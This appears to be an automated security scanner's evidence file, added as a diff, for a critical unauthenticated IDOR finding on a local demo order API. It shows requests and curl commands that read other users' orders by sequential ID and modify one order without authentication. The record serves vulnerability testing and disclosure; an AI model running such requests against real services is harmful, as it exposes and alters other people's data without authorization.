@@ -1,0 +1,62 @@
+# AegisOps evidence bundle
+# Finding: Unauthenticated IDOR: sequential order objects readable and writable
+# Severity: critical · Check: idor-bac
+# Bundle sha256: 7956ca2fd019a8931080137597a0e05a6b70a22b9797fc74640b740dae6ccb10
+
+GET http://127.0.0.1:8765/api/orders/1001 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"id": 1001, "email": "alice@example.com", "item": "book", "total": 42, "state": "placed", "owner": "alice"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/orders/1001
+
+GET http://127.0.0.1:8765/api/orders/1002 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"id": 1002, "email": "bob@example.com", "item": "lamp", "total": 87, "state": "placed", "owner": "bob"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/orders/1002
+
+PUT http://127.0.0.1:8765/api/orders/1001 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{}
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"updated": true}
+
+--- reproducible curl ---
+curl -i -X PUT http://127.0.0.1:8765/api/orders/1001 -H 'Content-Type: application/json' --data '{}'
+
